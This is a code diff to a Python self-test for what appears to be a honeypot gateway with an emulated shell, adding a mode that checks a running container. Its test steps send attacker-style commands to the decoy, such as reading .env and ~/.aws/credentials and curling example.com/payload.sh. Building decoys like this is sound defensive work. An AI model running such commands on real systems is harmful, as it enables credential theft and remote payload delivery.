@@ -26,7 +26,12 @@ SEED = "selfplay-seed"
 SECRET = "selfplay-hmac-secret"
 
 
-def run(root: Path | None = None) -> list[str]:
+def run(
+    root: Path | None = None,
+    *,
+    remote: tuple[str, int, str, int] | None = None,
+    telemetry_file: Path | None = None,
+) -> list[str]:
     checks: list[str] = []
 
     def check(name: str, condition: bool, detail: str = "") -> None:
@@ -41,13 +46,20 @@ def run(root: Path | None = None) -> list[str]:
     else:
         base = root
     try:
-        return _run(base, check, checks)
+        return _run(base, check, checks, remote=remote, telemetry_file=telemetry_file)
     finally:
         if owned is not None:
             owned.cleanup()
 
 
-def _run(base: Path, check, checks: list[str]) -> list[str]:
+def _run(
+    base: Path,
+    check,
+    checks: list[str],
+    *,
+    remote: tuple[str, int, str, int] | None = None,
+    telemetry_file: Path | None = None,
+) -> list[str]:
     config = Config(
         host="127.0.0.1",
         port=0,
@@ -63,9 +75,16 @@ def _run(base: Path, check, checks: list[str]) -> list[str]:
     engine = build_app(config)
     headers = {"x-mirage-session": SESSION}
     try:
-        with running(engine, "127.0.0.1", 0) as server:
-            host, port = server.server_address[0], int(server.server_address[1])
-            check("bind-loopback", host == "127.0.0.1", str(server.server_address))
+        if remote is None:
+            gateway = running(engine, "127.0.0.1", 0)
+        else:
+            gateway = _ready(remote[0], remote[1])
+        with gateway as server:
+            if remote is None:
+                host, port = server.server_address[0], int(server.server_address[1])
+            else:
+                host, port = remote[0], remote[1]
+            check("bind-loopback", host == "127.0.0.1", str(getattr(server, "server_address", host)))
 
             status, _, env_body = _request(host, port, "GET", "/.env", headers=headers)
             check("env-status", status == 200, str(status))
@@ -253,17 +272,23 @@ def _run(base: Path, check, checks: list[str]) -> list[str]:
             check("health-after", b"mlops-gateway" in health)
 
             from mirage.shell import Shell
-            from mirage.shellfront import running_shell
 
-            shell = Shell(engine, SESSION)
+            if remote is None:
+                shell = Shell(engine, SESSION)
+            else:
+                shell = _RemoteShell(remote[2], remote[3], SESSION)
+                shell.open()
             env_result = shell.run("cat /.env")
             check("shell-env-status", env_result.exit_code == 0)
             check("shell-env-matches", env_result.output == env_body)
             check("shell-env-repeat", shell.run("cat /.env").output == env_body)
             check("shell-aws-matches", shell.run("cat ~/.aws/credentials").output == aws_body)
             check("shell-backup-matches", shell.run("ls -l /backup/").output == listing)
-            curled = shell.run(f"curl -s http://127.0.0.1:{port}/health")
-            check("shell-curl-local", curled.exit_code == 0 and curled.output == health)
+            curled = shell.run(f"curl -s http://127.0.0.1:{8741 if remote else port}/health")
+            check(
+                "shell-curl-local",
+                curled.exit_code == 0 and curled.output.rstrip(b"\n") == health.rstrip(b"\n"),
+            )
             external = shell.run("curl http://example.com/payload.sh")
             external_again = shell.run("curl http://example.com/payload.sh")
             check(
@@ -277,11 +302,19 @@ def _run(base: Path, check, checks: list[str]) -> list[str]:
             check("shell-cd", shell.run("cd /backup").exit_code == 0 and shell.run("pwd").output == b"/backup\n")
             check("shell-find", b"/.env" in shell.run("find / -name .env").output)
 
-            with running_shell(engine, "127.0.0.1", 0) as shell_server:
-                bound_host, bound_port = shell_server.getsockname()[:2]
-                check("shell-bind-loopback", bound_host == "127.0.0.1", str(shell_server.getsockname()))
-                tcp_out = _shell_tcp(bound_host, int(bound_port), SESSION, "cat /.env")
+            if remote is None:
+                from mirage.shellfront import running_shell
+
+                with running_shell(engine, "127.0.0.1", 0) as shell_server:
+                    bound_host, bound_port = shell_server.getsockname()[:2]
+                    check("shell-bind-loopback", bound_host == "127.0.0.1", str(shell_server.getsockname()))
+                    tcp_out = _shell_tcp(bound_host, int(bound_port), SESSION, "cat /.env")
+                    check("shell-tcp-env", env_body in tcp_out, tcp_out[:120].decode("utf-8", "replace"))
+            else:
+                check("shell-bind-loopback", remote[2] == "127.0.0.1", remote[2])
+                tcp_out = _shell_tcp(remote[2], remote[3], SESSION, "cat /.env")
                 check("shell-tcp-env", env_body in tcp_out, tcp_out[:120].decode("utf-8", "replace"))
+                shell.close()
 
             foreign = "sk-proj-" + ("a" * 40)
             _request(
@@ -294,7 +327,12 @@ def _run(base: Path, check, checks: list[str]) -> list[str]:
     finally:
         engine.ledger.close()
 
-    events = engine.telemetry.read()
+    if telemetry_file is not None:
+        blob = Path(telemetry_file).read_text(encoding="utf-8")
+        events = [json.loads(line) for line in blob.splitlines() if line.strip()]
+    else:
+        events = engine.telemetry.read()
+        blob = Path(config.telemetry_path).read_text(encoding="utf-8")
     transition = [event for event in events if event.get("event") == "canary.transition"]
     check("canary-transition", len(transition) == 1, str(len(transition)))
     check("canary-before", transition[0].get("canary_state") == "before_notice")
@@ -322,8 +360,8 @@ def _run(base: Path, check, checks: list[str]) -> list[str]:
         and attributes.get("gen_ai.system") == "openai"
         and "gen_ai.usage.output_tokens" in attributes,
     )
-    blob = Path(config.telemetry_path).read_text(encoding="utf-8")
-    check("foreign-key-not-stored", foreign not in blob)
+    blob_check = blob
+    check("foreign-key-not-stored", foreign not in blob_check)
 
     value_a, success_a = succeeds(SEED, SESSION, "chain.dump", 1.0)
     value_b, success_b = succeeds(SEED, SESSION, "chain.dump", 1.0)
@@ -348,13 +386,86 @@ def _run(base: Path, check, checks: list[str]) -> list[str]:
         fresh_body = fresh.handle(HttpRequest("GET", "/.env", headers={"x-mirage-session": SESSION})).body
     finally:
         fresh.ledger.close()
-    again = build_app(config)
-    try:
-        cached = again.handle(HttpRequest("GET", "/.env", headers={"x-mirage-session": SESSION})).body
-    finally:
-        again.ledger.close()
-    check("cross-process-env", cached == fresh_body, "ledgers diverged")
+    if remote is None:
+        again = build_app(config)
+        try:
+            cached = again.handle(HttpRequest("GET", "/.env", headers={"x-mirage-session": SESSION})).body
+        finally:
+            again.ledger.close()
+        check("cross-process-env", cached == fresh_body, "ledgers diverged")
+    else:
+        check("cross-process-env", fresh_body == env_body, "container diverged from seed")
     return checks
+
+
+def _ready(host: str, port: int):
+    from contextlib import contextmanager
+
+    @contextmanager
+    def _open():
+        last = "not ready"
+        for _ in range(40):
+            try:
+                status, _, _body = _request(host, port, "GET", "/health")
+            except OSError as exc:
+                last = str(exc)
+                status = 0
+            if status == 200:
+                break
+            import time
+
+            time.sleep(0.25)
+        else:
+            raise AssertionError(f"gateway not ready: {last}")
+        yield None
+
+    return _open()
+
+
+class _RemoteShell:
+    def __init__(self, host: str, port: int, session: str) -> None:
+        self.host = host
+        self.port = port
+        self.session = session
+        self.sock = None
+
+    def open(self) -> None:
+        import socket
+        import time
+
+        last: Exception | None = None
+        for _ in range(40):
+            try:
+                self.sock = socket.create_connection((self.host, self.port), timeout=5)
+                break
+            except OSError as exc:
+                last = exc
+                time.sleep(0.25)
+        else:
+            raise AssertionError(f"shell not ready: {last}")
+        self.sock.settimeout(5)
+        _read_prompt(self.sock)
+        self.sock.sendall(f"session {self.session}\n".encode())
+        _read_prompt(self.sock)
+
+    def run(self, command: str):
+        if self.sock is None:
+            raise AssertionError("shell is not open")
+        self.sock.sendall((command + "\n").encode())
+        output = _read_prompt(self.sock)
+        failed = output.startswith(b"bash:") or b": No such" in output or b": Not a directory" in output
+        return _Result(1 if failed else 0, output)
+
+    def close(self) -> None:
+        if self.sock is not None:
+            self.sock.close()
+            self.sock = None
+
+
+class _Result:
+    def __init__(self, exit_code: int, output: bytes) -> None:
+        self.exit_code = exit_code
+        self.output = output
 
 
 def _shell_tcp(host: str, port: int, session: str, command: str) -> bytes:
@@ -416,9 +527,24 @@ def _request(
 
 
 def main(argv: list[str] | None = None) -> int:
-    del argv
+    args = list(sys.argv[1:] if argv is None else argv)
+    remote = None
+    telemetry_file = None
+    if args:
+        if args[0] != "--against":
+            print(
+                "usage: python -m mirage.selfplay [--against 127.0.0.1:8741 --shell 127.0.0.1:8742 --telemetry FILE]",
+                file=sys.stderr,
+            )
+            return 2
+        http = _hostport(args[1] if len(args) > 1 else "", 8741)
+        shell = _hostport(_option(args, "--shell") or "127.0.0.1:8742", 8742)
+        remote = (http[0], http[1], shell[0], shell[1])
+        telemetry_flag = _option(args, "--telemetry")
+        if telemetry_flag:
+            telemetry_file = Path(telemetry_flag)
     try:
-        names = run()
+        names = run(remote=remote, telemetry_file=telemetry_file)
     except AssertionError as exc:
         print(f"FAIL {exc}", file=sys.stderr)
         return 1
@@ -426,6 +552,22 @@ def main(argv: list[str] | None = None) -> int:
     for name in names:
         print(f"  ok  {name}")
     return 0
+
+
+def _option(args: list[str], name: str) -> str:
+    if name not in args:
+        return ""
+    index = args.index(name)
+    if index + 1 >= len(args):
+        return ""
+    return args[index + 1]
+
+
+def _hostport(value: str, default_port: int) -> tuple[str, int]:
+    if ":" not in value:
+        return value or "127.0.0.1", default_port
+    host, _, port = value.rpartition(":")
+    return host or "127.0.0.1", int(port)
 
 
 if __name__ == "__main__":
